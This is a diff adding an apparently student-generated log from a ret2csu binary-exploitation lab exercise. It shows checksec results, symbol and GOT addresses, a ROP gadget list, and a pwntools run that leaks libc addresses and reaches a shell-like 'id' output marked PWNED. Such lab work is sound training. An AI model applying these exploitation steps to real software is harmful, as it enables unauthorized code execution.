@@ -1,0 +1,74 @@
+############################################################
+# 07_level5_ret2csu  (cwd: /mnt/e/2A/2A/柴俊雪_202649210129013_EX2A/柴俊雪_202649210129013_ex2A_src/07_level5_ret2csu)
+############################################################
+
+===== checksec =====
+RELRO:      Partial RELRO
+Stack:      No canary found
+NX:         NX enabled
+PIE:        No PIE (0x400000)
+Stripped:   No
+
+===== key symbols (plt/got/main/bss) =====
+arch: 64-bit
+main                     = 0x400587
+_start                   = 0x400470
+-- plt --
+  __gmon_start__       = 0x400460
+  __libc_start_main    = 0x400450
+  level5.c             = 0x400464
+  read                 = 0x400440
+  write                = 0x400430
+-- got --
+  __gmon_start__       = 0x600ff8
+  __libc_start_main    = 0x601028
+  read                 = 0x601020
+  write                = 0x601018
+bss() = 0x601040
+
+===== gadgets (pop|ret) =====
+Gadgets information
+============================================================
+0x000000000040061c : pop r12 ; pop r13 ; pop r14 ; pop r15 ; ret
+0x000000000040061e : pop r13 ; pop r14 ; pop r15 ; ret
+0x0000000000400620 : pop r14 ; pop r15 ; ret
+0x0000000000400622 : pop r15 ; ret
+0x000000000040061b : pop rbp ; pop r12 ; pop r13 ; pop r14 ; pop r15 ; ret
+0x000000000040061f : pop rbp ; pop r14 ; pop r15 ; ret
+0x00000000004004d0 : pop rbp ; ret
+0x0000000000400623 : pop rdi ; ret
+0x0000000000400621 : pop rsi ; pop r15 ; ret
+0x000000000040061d : pop rsp ; pop r13 ; pop r14 ; pop r15 ; ret
+0x0000000000400419 : ret
+
+Unique gadgets found: 11
+
+===== exploit run =====
+[*] '/mnt/e/2A/2A/柴俊雪_202649210129013_EX2A/柴俊雪_202649210129013_ex2A_src/07_level5_ret2csu/level5'
+    Arch:       amd64-64-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x400000)
+    Stripped:   No
+[*] '/mnt/e/2A/2A/柴俊雪_202649210129013_EX2A/柴俊雪_202649210129013_ex2A_src/07_level5_ret2csu/libc.so.6'
+    Arch:       amd64-64-little
+    RELRO:      Partial RELRO
+    Stack:      Canary found
+    NX:         NX enabled
+    PIE:        PIE enabled
+[x] Starting local process './ld-linux-x86-64.so.2'
+[+] Starting local process './ld-linux-x86-64.so.2': pid 524
+[*] leak write = 0x77bae5580280
+[*] libc base = 0x77bae5489000
+[*] execve    = 0x77bae5555770
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 102B
+[x] Receiving all data: 129B
+[+] Receiving all data: Done (129B)
+[*] Stopped process './ld-linux-x86-64.so.2' (pid 524)
+uid=1000(xue) gid=1000(xue) groups=1000(xue),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users)
+===PWNED_level5_ret2csu===
+
+
